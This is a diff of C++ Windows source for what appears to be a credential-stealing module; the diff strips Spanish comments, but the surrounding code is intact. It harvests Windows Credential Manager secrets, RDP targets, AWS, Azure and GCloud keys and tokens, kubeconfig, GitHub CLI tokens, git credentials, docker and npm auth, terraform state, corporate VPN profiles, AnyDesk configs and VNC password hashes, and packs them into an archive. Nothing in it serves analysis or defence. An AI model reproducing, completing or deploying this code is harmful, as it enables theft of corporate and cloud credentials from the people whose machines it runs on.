@@ -1,4 +1,4 @@
-#include "corp.h"
+﻿#include "corp.h"
 #include "../utils/str.h"
 #include <windows.h>
 #include <wincred.h>
@@ -109,7 +109,7 @@ static void CAddFile(CCtx& c, const std::string& full, const std::string& rel, s
 static void CAddText(CCtx& c, const std::string& rel, const std::string& txt) {
     if (!txt.empty()) CAddBuf(c, rel, (const uint8_t*)txt.data(), txt.size());
 }
-// Copia best-effort de un dir filtrando por extensiones ("" = todas)
+
 static void CDir(CCtx& c, const std::string& dir, const std::string& zipPre,
                  int maxFiles, const char** exts, int nexts, size_t cap) {
     if (!CIsDir(dir)) return;
@@ -135,18 +135,18 @@ static void CDir(CCtx& c, const std::string& dir, const std::string& zipPre,
     }
 }
 
-// ---- blob de CredMan a texto: UTF-16 si parece texto, si no hex (truncado) ----
+
 static std::string BlobToStr(const BYTE* blob, DWORD cb) {
     if (!blob || cb == 0) return "(empty)";
     if (cb > 4096) cb = 4096;
-    // heuristica UTF-16LE: tamano par y mayoria printable ASCII en pos pares
+
     bool wide = (cb >= 2 && (cb % 2) == 0);
     if (wide) {
         size_t print = 0, total = cb / 2;
         for (DWORD i = 0; i < cb; i += 2) {
             BYTE lo = blob[i], hi = blob[i + 1];
             if (hi == 0 && lo >= 0x20 && lo < 0x7F) print++;
-            else if (lo == 0 && hi == 0) print++;  // terminador
+            else if (lo == 0 && hi == 0) print++;
             else break;
         }
         if (total > 0 && print * 2 >= total) {
@@ -157,7 +157,7 @@ static std::string BlobToStr(const BYTE* blob, DWORD cb) {
             return u.empty() ? "(empty)" : u;
         }
     }
-    // hextruncado
+
     std::string o;
     o.reserve(cb * 2 + 16);
     char hb[4];
@@ -176,7 +176,7 @@ static const char* CredTypeName(DWORD t) {
     return "other";
 }
 
-// ---- 1. Windows Credential Manager (git:, TERMSRV/*, Outlook, OneDrive...) ----
+
 static void GrabCredMan(CCtx& c) {
     PCREDENTIALW* arr = nullptr;
     DWORD n = 0;
@@ -201,7 +201,7 @@ static void GrabCredMan(CCtx& c) {
     if (kept > 0) CAddText(c, "Corp/CredMan.txt", txt);
 }
 
-// ---- helpers de registro ----
+
 static std::string RegSz(HKEY h, const wchar_t* val) {
     wchar_t b[2048];
     DWORD cb = sizeof(b), tp = 0;
@@ -210,9 +210,9 @@ static std::string RegSz(HKEY h, const wchar_t* val) {
     return WideToUtf8(std::wstring(b, cb / 2));
 }
 
-// ---- 2. RDP: *.rdp + registro Terminal Server Client ----
+
 static void GrabRdp(CCtx& c, const std::string& home) {
-    // ficheros .rdp (pequenos, sin password en claro salvo flag)
+
     if (!home.empty()) {
         const char* tops[] = {"\\Documents", "\\Desktop"};
         for (auto t : tops) {
@@ -234,7 +234,7 @@ static void GrabRdp(CCtx& c, const std::string& home) {
                 if (!f) continue;
                 std::string b((std::istreambuf_iterator<char>(f)), std::istreambuf_iterator<char>());
                 if (b.empty()) continue;
-                // preview: full address
+
                 size_t p = CLower(b).find("full address");
                 if (p != std::string::npos) {
                     size_t col = b.find(':', p);
@@ -248,7 +248,7 @@ static void GrabRdp(CCtx& c, const std::string& home) {
             }
         }
     }
-    // registro: servidores + UsernameHint (passwords viven en CredMan TERMSRV/*)
+
     std::string txt;
     HKEY hsrv = nullptr;
     if (RegOpenKeyExW(HKEY_CURRENT_USER,
@@ -288,9 +288,9 @@ static void GrabRdp(CCtx& c, const std::string& home) {
     }
 }
 
-// ---- 3. Cloud CLIs: AWS / Azure / GCloud ----
+
 static void GrabCloud(CCtx& c, const std::string& home, const std::string& appdata) {
-    // AWS: access keys en claro
+
     if (!home.empty()) {
         std::string aws = home + "\\.aws";
         CAddFile(c, aws + "\\credentials", "Corp/Cloud/AWS_credentials", 256 * 1024);
@@ -312,12 +312,12 @@ static void GrabCloud(CCtx& c, const std::string& home, const std::string& appda
             }
         }
     }
-    // Azure: tokens y perfil
+
     if (!home.empty()) {
         std::string az = home + "\\.azure";
         static const char* kAz[] = {".json"};
         CDir(c, az, "Corp/Cloud/Azure", 8, kAz, 1, 2 * 1024 * 1024);
-        // preview: subscriptions desde azureProfile.json
+
         std::string prof = az + "\\azureProfile.json";
         if (CHasFile(prof)) {
             std::ifstream f(prof, std::ios::binary);
@@ -338,7 +338,7 @@ static void GrabCloud(CCtx& c, const std::string& home, const std::string& appda
             }
         }
     }
-    // GCloud: ADC (refresh_token!) + dbs capadas
+
     if (!appdata.empty()) {
         std::string gc = appdata + "\\gcloud";
         CAddFile(c, gc + "\\application_default_credentials.json", "Corp/Cloud/GCloud_adc.json", 256 * 1024);
@@ -363,9 +363,9 @@ static void GrabCloud(CCtx& c, const std::string& home, const std::string& appda
     }
 }
 
-// ---- 4. DevOps: kube / gh / git / docker / npm / pip / terraform ----
+
 static void GrabDevOps(CCtx& c, const std::string& home, const std::string& appdata, const std::string& local) {
-    // kubeconfig (tokens/certs en claro muchas veces)
+
     if (!home.empty()) {
         std::string kc = home + "\\.kube\\config";
         if (CHasFile(kc)) {
@@ -384,7 +384,7 @@ static void GrabDevOps(CCtx& c, const std::string& home, const std::string& appd
             }
         }
     }
-    // GitHub CLI hosts.yml (oauth_token en claro)
+
     {
         std::vector<std::string> cand;
         if (!appdata.empty()) cand.push_back(appdata + "\\GitHub CLI\\hosts.yml");
@@ -407,7 +407,7 @@ static void GrabDevOps(CCtx& c, const std::string& home, const std::string& appd
             }
         }
     }
-    // git-credentials (user:pass@host en claro) + gitconfig (labels)
+
     if (!home.empty()) {
         std::string gcred = home + "\\.git-credentials";
         if (CHasFile(gcred)) {
@@ -447,7 +447,7 @@ static void GrabDevOps(CCtx& c, const std::string& home, const std::string& appd
             }
         }
     }
-    // docker config.json (auths base64) + npmrc + pip.ini
+
     if (!home.empty()) {
         std::string dc = home + "\\.docker\\config.json";
         if (CHasFile(dc)) {
@@ -477,7 +477,7 @@ static void GrabDevOps(CCtx& c, const std::string& home, const std::string& appd
     }
     if (!appdata.empty())
         CAddFile(c, appdata + "\\pip\\pip.ini", "Corp/DevOps/pip.ini", 64 * 1024);
-    // terraform: tfstate/tfvars en tops (pueden traer secrets de infra)
+
     if (!home.empty()) {
         const char* tops[] = {"\\Desktop", "\\Documents", "\\Downloads"};
         static const char* kTf[] = {".tfstate", ".tfvars"};
@@ -506,7 +506,7 @@ static void GrabDevOps(CCtx& c, const std::string& home, const std::string& appd
     }
 }
 
-// ---- 5. VPNs corporativos: AnyConnect / FortiClient / GlobalProtect / Zscaler / Pulse ----
+
 static void GrabCorpVpn(CCtx& c, const std::string& local, const std::string& appdata) {
     static const char* kXml[] = {".xml", ".conf", ".ini", ".json", ".txt", ".config"};
     if (!local.empty()) {
@@ -526,10 +526,10 @@ static void GrabCorpVpn(CCtx& c, const std::string& local, const std::string& ap
         CDir(c, appdata + "\\GlobalProtect", "Corp/VPN/GlobalProtect-App", 8, kXml, 6, 512 * 1024);
         CDir(c, appdata + "\\Pulse Secure", "Corp/VPN/Pulse-App", 8, kXml, 6, 512 * 1024);
     }
-    // programa Files legible: perfiles AnyConnect globales
+
     CDir(c, "C:\\ProgramData\\Cisco\\Cisco AnyConnect Secure Mobility Client\\Profile",
          "Corp/VPN/AnyConnect-Global", 8, kXml, 6, 512 * 1024);
-    // preview: cuenta vendors con ficheros
+
     std::set<std::string> vendors;
     for (auto& f : c.o->files) {
         if (f.rel.rfind("Corp/VPN/", 0) != 0) continue;
@@ -539,7 +539,7 @@ static void GrabCorpVpn(CCtx& c, const std::string& local, const std::string& ap
     for (auto& v : vendors) CAccount(c, "vpn-corp: " + v);
 }
 
-// ---- 6. Acceso remoto: AnyDesk / RustDesk / VNC ----
+
 static void GrabRemote(CCtx& c, const std::string& appdata, const std::string& local) {
     if (!appdata.empty()) {
         CAddFile(c, appdata + "\\AnyDesk\\system.conf", "Corp/Remote/AnyDesk_system.conf", 64 * 1024);
@@ -552,7 +552,7 @@ static void GrabRemote(CCtx& c, const std::string& appdata, const std::string& l
     }
     if (!local.empty())
         CAddFile(c, local + "\\AnyDesk\\user.conf", "Corp/Remote/AnyDesk_user_local.conf", 64 * 1024);
-    // VNC: passwords cifrados en registro -> raw para offline
+
     const wchar_t* vncKeys[] = {
         L"Software\\RealVNC\\WinVNC4", L"Software\\RealVNC\\vncserver",
         L"Software\\TightVNC\\Server", L"Software\\ORL\\WinVNC3",
